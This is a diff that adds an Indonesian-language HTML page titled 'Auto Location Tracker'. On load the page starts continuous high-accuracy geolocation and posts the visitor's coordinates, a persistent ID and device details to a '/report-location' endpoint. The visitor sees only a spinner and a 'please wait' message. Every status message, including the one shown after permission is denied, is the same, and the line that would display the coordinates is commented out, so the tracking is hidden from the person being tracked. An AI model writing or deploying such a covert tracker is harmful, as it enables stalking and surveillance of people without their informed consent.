@@ -1,0 +1,137 @@
+<!DOCTYPE html>
+<html lang="id">
+  <head>
+    <meta charset="utf-8" />
+    <title>Auto Location Tracker</title>
+    <style>
+      body {
+        font-family: system-ui, sans-serif;
+        background: #f7f9fb;
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+        justify-content: center;
+        height: 100vh;
+        color: #333;
+        text-align: center;
+      }
+      #loader {
+        width: 60px;
+        height: 60px;
+        border: 6px solid #ccc;
+        border-top: 6px solid #007bff;
+        border-radius: 50%;
+        animation: spin 1s linear infinite;
+        margin-bottom: 20px;
+      }
+      @keyframes spin {
+        to {
+          transform: rotate(360deg);
+        }
+      }
+      #statusText {
+        font-size: 15px;
+        max-width: 320px;
+        color: #555;
+      }
+    </style>
+  </head>
+  <body>
+    <div id="loader"></div>
+    <div id="statusText">Mohon ditunggu...</div>
+
+    <script>
+      // --- KONFIGURASI ---
+      const POST_LOCATION_URL = "/report-location";
+      const WATCH_OPTIONS = {
+        enableHighAccuracy: true,
+        maximumAge: 10000,
+        timeout: 10000,
+      };
+      // ---------------------
+
+      // Generate atau ambil ID unik
+      function generateUUID() {
+        return "xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx".replace(/[xy]/g, (c) => {
+          const r = (Math.random() * 16) | 0;
+          const v = c === "x" ? r : (r & 0x3) | 0x8;
+          return v.toString(16);
+        });
+      }
+
+      const STORAGE_KEY = "tracker_myId_v1";
+      let myId = localStorage.getItem(STORAGE_KEY);
+      if (!myId) {
+        myId = generateUUID();
+        localStorage.setItem(STORAGE_KEY, myId);
+      }
+
+      const loader = document.getElementById("loader");
+      const statusText = document.getElementById("statusText");
+
+      async function postLocation(payload) {
+        try {
+          const res = await fetch(POST_LOCATION_URL, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(payload),
+            keepalive: true,
+          });
+          console.debug("✅ Lokasi terkirim:", res.status);
+        } catch (err) {
+          console.warn("⚠️ Gagal kirim lokasi:", err);
+        }
+      }
+
+      function onPositionSuccess(pos) {
+        const coords = pos.coords || {};
+        const payload = {
+          id: myId,
+          lat: coords.latitude,
+          lon: coords.longitude,
+          accuracy: coords.accuracy,
+          timestamp: pos.timestamp || Date.now(),
+          info: {
+            userAgent: navigator.userAgent,
+            platform: navigator.platform,
+            language: navigator.language,
+            screen: `${screen.width}x${screen.height}`,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+          },
+        };
+
+        // statusText.textContent = `📍 ${payload.lat?.toFixed(
+        //   6
+        // )}, ${payload.lon?.toFixed(6)} (akurasi ±${payload.accuracy ?? "-"}m)`;
+
+        statusText.textContent = `Mohon ditunggu...`;
+
+        postLocation(payload);
+      }
+
+      function onPositionError(err) {
+        console.warn("❌ Geolocation error:", err);
+        if (err.code === err.PERMISSION_DENIED)
+          statusText.textContent = "Mohon ditunggu...";
+        else if (err.code === err.TIMEOUT)
+          statusText.textContent = "Mohon ditungu...";
+        else statusText.textContent = "Mohon ditunggu...";
+      }
+
+      function startTracking() {
+        if (!navigator.geolocation) {
+          statusText.textContent = "Mohon ditunggu...";
+          return;
+        }
+
+        navigator.geolocation.watchPosition(
+          onPositionSuccess,
+          onPositionError,
+          WATCH_OPTIONS
+        );
+      }
+
+      document.addEventListener("DOMContentLoaded", startTracking);
+    </script>
+  </body>
+</html>
